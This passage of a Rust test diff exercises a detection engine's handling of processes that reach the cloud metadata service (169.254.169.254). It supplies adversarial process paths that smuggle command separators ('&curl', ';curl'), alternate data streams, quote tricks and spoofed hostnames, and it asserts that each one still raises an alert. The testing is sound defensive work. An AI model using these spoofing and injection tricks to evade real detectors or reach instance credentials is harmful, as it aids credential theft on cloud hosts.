+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-25" }
+                }),
+            ),
+            (
+                "win-powershell-args",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-powershell-args" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\powershell -f foo\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-26" }
+                }),
+            ),
+            (
+                "win-slash-switch",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-slash-switch" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\evil.exe/c\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-27" }
+                }),
+            ),
+            (
+                "win-nbsp-args",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-nbsp-args" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\evil.exe\u{00a0}-c\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-28" }
+                }),
+            ),
+            (
+                "win-ads-colon",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-ads-colon" },
+                    "actor": { "process": { "name": "amazon-ssm-agent.exe", "file": { "path": "C:\\Program Files\\Amazon\\SSM\\amazon-ssm-agent.exe:evil" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-29" }
+                }),
+            ),
+            (
+                "posix-colon-stream",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "posix-colon-stream" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/waagent:stream" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-30" }
+                }),
+            ),
+            (
+                "posix-dot-seg",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "posix-dot-seg" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/./waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-31" }
+                }),
+            ),
+            (
+                "win-trailing-file-dot",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-trailing-file-dot" },
+                    "actor": { "process": { "name": "amazon-ssm-agent.exe", "file": { "path": "C:\\Program Files\\Amazon\\SSM\\amazon-ssm-agent.exe." } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-32" }
+                }),
+            ),
+            (
+                "win-trailing-dir-dot",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-trailing-dir-dot" },
+                    "actor": { "process": { "name": "amazon-ssm-agent.exe", "file": { "path": "C:\\Program Files\\Amazon\\SSM.\\amazon-ssm-agent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-33" }
+                }),
+            ),
+            (
+                "leading-space-path",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "leading-space-path" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": " /usr/bin/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-34" }
+                }),
+            ),
+            (
+                "trailing-space-path",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "trailing-space-path" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/waagent " } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-35" }
+                }),
+            ),
+            (
+                "quoted-padded-path",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "quoted-padded-path" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "\" /usr/bin/waagent \"" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-36" }
+                }),
+            ),
+            (
+                "unbalanced-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "unbalanced-quote" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "\"/usr/bin/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-37" }
+                }),
+            ),
+            (
+                "trailing-newline",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "trailing-newline" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/waagent\n" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-38" }
+                }),
+            ),
+            (
+                "win-trailing-slash",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-trailing-slash" },
+                    "actor": { "process": { "name": "amazon-ssm-agent.exe", "file": { "path": "C:\\Program Files\\Amazon\\SSM\\" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-39" }
+                }),
+            ),
+            (
+                "name-trailing-newline",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "name-trailing-newline" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "waagent\n" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-40" }
+                }),
+            ),
+            // Round 4 hardening vectors: bare-name unbalanced/mismatched/doubled quotes,
+            // path mismatched/doubled quotes, and non-whitespace command separators.
+            (
+                "bare-unbalanced-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "bare-unbalanced-quote" },
+                    "actor": { "process": { "name": "\"waagent" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-41" }
+                }),
+            ),
+            (
+                "bare-mismatched-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "bare-mismatched-quote" },
+                    "actor": { "process": { "name": "'waagent\"" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-42" }
+                }),
+            ),
+            (
+                "bare-doubled-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "bare-doubled-quote" },
+                    "actor": { "process": { "name": "\"\"waagent\"\"" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-43" }
+                }),
+            ),
+            (
+                "secondary-file-name-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "secondary-file-name-quote" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "\"waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-44" }
+                }),
+            ),
+            (
+                "path-mismatched-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "path-mismatched-quote" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "'/usr/bin/waagent\"" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-45" }
+                }),
+            ),
+            (
+                "path-doubled-quote",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "path-doubled-quote" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "\"\"/usr/bin/waagent\"\"" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-46" }
+                }),
+            ),
+            (
+                "win-cmd-ampersand",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-cmd-ampersand" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\evil.exe&curl\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-47" }
+                }),
+            ),
+            (
+                "win-cmd-comma",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-cmd-comma" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\evil.exe,arg\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-48" }
+                }),
+            ),
+            (
+                "posix-semicolon-cmd",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "posix-semicolon-cmd" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/opt/aws/evil;curl/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-49" }
+                }),
+            ),
+            (
+                "spoof-gcp-domain-tmp",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "spoof-gcp-domain-tmp" },
+                    "actor": { "process": { "name": "google_guest_agent", "file": { "path": "/tmp/google_guest_agent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "hostname": "metadata.google.internal", "port": 80 },
+                    "metadata": { "uid": "adv-50" }
+                }),
+            ),
+        ];
+
+        let hostile_recs: Vec<OcsfRecord> = hostile_cases
+            .iter()
+            .enumerate()
+            .map(|(i, (_, body))| make_custom_test_record(base_ts + i as i64 * 1000, 4001, "edr", body.clone()))
+            .collect();
+        let hostile_delta =
+            build_behavior_delta_from_records("imds-adv", "t-adv", &hostile_recs, budget, 0, false);
+        for (host, _) in &hostile_cases {
+            let edge = hostile_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetHostInternalLateral && e.subject == *host)
+                .unwrap_or_else(|| panic!("expected IMDS edge for {host}"));
+            assert!(
+                edge.object.starts_with("imds:"),
+                "adversarial case {host} must stay imds:, got {}",
+                edge.object
+            );
+            assert_ne!(
+                edge.flags & EDGE_FLAG_PRIVILEGED,
+                0,
+                "adversarial case {host} must stay EDGE_FLAG_PRIVILEGED"
+            );
+            let proc_edge = hostile_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetProcessDestination && e.subject == *host)
+                .unwrap_or_else(|| panic!("expected NetProcessDestination edge for hostile {host}"));
+            assert_eq!(
+                proc_edge.flags & (EDGE_FLAG_SHADOW | EDGE_FLAG_RUNTIME_SHADOW_GUARD),
+                0,
+                "hostile IMDS NetProcessDestination on {host} must stay live non-shadow"
+            );
+        }
+
+        // Positive coverage for legitimate nested Windows cloud guest paths (SSM, GCP Compute Engine,
+        // balanced-quoted ImagePath) + GCP domain-bearing `metadata.google.internal` with 169.254.169.254,
+        // PLUS negative spoofed-PTR check (public IP with `metadata.google.internal` must stay live!).
+        let positive_and_domain_recs = vec![
+            make_custom_test_record(
+                base_ts + 40_000,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-ssm-01" },
+                    "actor": { "process": { "name": "amazon-ssm-agent.exe", "file": { "path": "\"C:\\Program Files\\Amazon\\SSM\\amazon-ssm-agent.exe\"" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "pos-win-ssm" }
+                }),
+            ),
+            make_custom_test_record(
+                base_ts + 41_000,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-gcp-01" },
+                    "actor": { "process": { "name": "google_guest_agent.exe", "file": { "path": "C:\\Program Files\\Google\\Compute Engine\\agent\\google_guest_agent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "hostname": "metadata.google.internal", "port": 80 },
+                    "metadata": { "uid": "pos-win-gcp-domain" }
+                }),
+            ),
+            make_custom_test_record(
+                base_ts + 41_500,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win-gcp-x86" },
+                    "actor": { "process": { "name": "google_guest_agent.exe", "file": { "path": "C:\\Program Files (x86)\\Google\\Compute Engine\\agent\\google_guest_agent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "hostname": "metadata.google.internal", "port": 80 },
+                    "metadata": { "uid": "pos-win-gcp-x86" }
+                }),
+            ),
+            make_custom_test_record(
+                base_ts + 42_000,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "spoof-ptr-c2" },
+                    "actor": { "process": { "name": "google_guest_agent", "file": { "path": "/usr/bin/google_guest_agent" } } },
+                    "dst_endpoint": { "ip": "198.51.100.42", "hostname": "metadata.google.internal", "port": 443 },
+                    "metadata": { "uid": "neg-spoof-ptr" }
+                }),
+            ),
+        ];
+        let pos_delta = build_behavior_delta_from_records(
+            "imds-pos-dom",
+            "t-adv",
+            &positive_and_domain_recs,
+            budget,
+            0,
+            false,
+        );
+        for host in ["win-ssm-01", "win-gcp-01", "win-gcp-x86"] {
+            let lat = pos_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetHostInternalLateral && e.subject == host)
+                .unwrap_or_else(|| panic!("expected IMDS edge for {host}"));
+            assert!(lat.object.starts_with("imds_agent:"), "{host} should be imds_agent:, got {}", lat.object);
+            assert_eq!(lat.flags & EDGE_FLAG_PRIVILEGED, 0);
+            let npd = pos_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetProcessDestination && e.subject == host)
+                .unwrap_or_else(|| panic!("expected NetProcessDestination for {host}"));
+            if host.starts_with("win-gcp") {
+                assert!(
+                    npd.object.contains("google.internal"),
+                    "{host} must exercise the domain-bearing NetProcessDestination branch, got {}",
+                    npd.object
+                );
+            }
+            assert_ne!(
+                npd.flags & EDGE_FLAG_RUNTIME_SHADOW_GUARD,
+                0,
+                "{host} IMDS NetProcessDestination must carry EDGE_FLAG_RUNTIME_SHADOW_GUARD (incl. GCP metadata.google.internal)"
+            );
+            assert_eq!(
+                classify_edge_sequence_state(BehaviorRelation::NetProcessDestination, &npd.object, npd.flags),
+                None,
+                "{host} IMDS NetProcessDestination must not emit SEQ_STATE_EXT_C2"
+            );
+        }
+        let spoof_npd = pos_delta
+            .edges
+            .iter()
+            .find(|e| e.relation == BehaviorRelation::NetProcessDestination && e.subject == "spoof-ptr-c2" && e.object.contains("google.internal"))
+            .expect("expected NetProcessDestination for spoof-ptr-c2");
+        assert_eq!(
+            spoof_npd.flags & (EDGE_FLAG_SHADOW | EDGE_FLAG_RUNTIME_SHADOW_GUARD),
+            0,
+            "public IP with spoofed metadata.google.internal hostname MUST stay live non-shadow"
+        );
+
+        // Trusted AWS IPv6 IMDS (`fd00:ec2::254`) from trusted /usr/bin/amazon-ssm-agent
+        let ipv6_trusted = vec![make_custom_test_record(
+            base_ts + 50_000,
+            4001,
+            "edr",
+            json!({
+                "class_uid": 4001,
+                "device": { "hostname": "aws-v6-01" },
+                "actor": { "process": { "name": "amazon-ssm-agent", "file": { "path": "/usr/bin/amazon-ssm-agent" } } },
+                "dst_endpoint": { "ip": "fd00:ec2::254", "port": 80 },
+                "metadata": { "uid": "trusted-v6" }
+            }),
+        )];
+        let v6_delta =
+            build_behavior_delta_from_records("imds-v6", "t-adv", &ipv6_trusted, budget, 0, false);
+        let v6_edge = v6_delta
+            .edges
+            .iter()
+            .find(|e| e.relation == BehaviorRelation::NetHostInternalLateral && e.subject == "aws-v6-01")
+            .expect("expected ipv6 trusted IMDS edge");
+        assert!(v6_edge.object.starts_with("imds_agent:"));
+        assert_eq!(v6_edge.flags & EDGE_FLAG_PRIVILEGED, 0);
+
+        // Coexistence on same host + Day 3+ maturation scoring:
+        // - Host `steady-vm` polls IMDS via trusted `/usr/sbin/waagent` on Days 0..2 -> stays quiet on Day 3
+        // - Same host `steady-vm` runs spoofed `/tmp/waagent` on Day 3 -> fires non-shadow privileged `imds:`!
+        // - Host `never-imds-vm` runs normal non-IMDS network traffic on Days 0..2, then suddenly sees
+        //   trusted `/usr/sbin/waagent` on Day 3 -> fires non-shadow (non-privileged) deviation!
+        let mut reducer = BehaviorLedgerReducer::new(BehaviorLedgerConfig {
+            budget,
+            ..Default::default()
+        });
+        for d in 0..3i64 {
+            let day_ts = base_ts + d * 86_400_000;
+            let day_recs = vec![
+                make_custom_test_record(
+                    day_ts,
+                    4001,
+                    "edr",
+                    json!({
+                        "class_uid": 4001,
+                        "device": { "hostname": "steady-vm" },
+                        "actor": { "process": { "name": "waagent", "file": { "path": "/usr/sbin/waagent" } } },
+                        "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                        "metadata": { "uid": format!("steady-d{d}") }
+                    }),
+                ),
+                make_custom_test_record(
+                    day_ts + 1_000,
+                    4001,
+                    "edr",
+                    json!({
+                        "class_uid": 4001,
+                        "device": { "hostname": "never-imds-vm" },
+                        "actor": { "process": { "name": "sshd", "file": { "path": "/usr/sbin/sshd" } } },
+                        "dst_endpoint": { "ip": "10.0.0.5", "port": 22 },
+                        "metadata": { "uid": format!("never-d{d}") }
+                    }),
+                ),
+            ];
+            let delta = build_behavior_delta_from_records(
+                &format!("warm-d{d}"),
+                "t-adv",
+                &day_recs,
+                budget,
+                0,
+                true,
+            );
+            let _ = reducer.fold_delta(&delta);
+        }
+
+        let day3_ts = base_ts + 3 * 86_400_000;
+        let day3_recs = vec![
+            make_custom_test_record(
+                day3_ts,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "steady-vm" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/sbin/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "d3-steady-ok" }
+                }),
+            ),
+            make_custom_test_record(
+                day3_ts + 1_000,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "steady-vm" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/tmp/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "d3-steady-spoof" }
+                }),
+            ),
+            make_custom_test_record(
+                day3_ts + 2_000,
+                4001,
+                "edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "never-imds-vm" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/sbin/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "d3-never-first" }
+                }),
+            ),
+        ];
+        let d3_delta =
+            build_behavior_delta_from_records("d3-check", "t-adv", &day3_recs, budget, 0, false);
+        let d3_devs = reducer.fold_delta(&d3_delta);
+        assert!(
+            !d3_devs.iter().any(|d| d.subject == "steady-vm"
+                && d.object.starts_with("imds_agent:")
+                && !d.shadow),
+            "already-baselined trusted waagent on steady-vm must stay silent on Day 3: {d3_devs:?}"
+        );
+        assert!(
+            d3_devs.iter().any(|d| d.subject == "steady-vm"
+                && d.object.starts_with("imds:")
+                && !d.shadow
+                && d.is_privileged_deviation()),
+            "spoofed /tmp/waagent on steady-vm must still fire privileged non-shadow IMDS even when legit waagent exists: {d3_devs:?}"
+        );
+        assert!(
+            d3_devs.iter().any(|d| d.subject == "never-imds-vm"
+                && d.object.starts_with("imds_agent:")
+                && !d.shadow
+                && !d.is_privileged_deviation()),
+            "matured Day-3+ host seeing waagent IMDS for first time must fire non-shadow deviation: {d3_devs:?}"
+        );
     }
 }
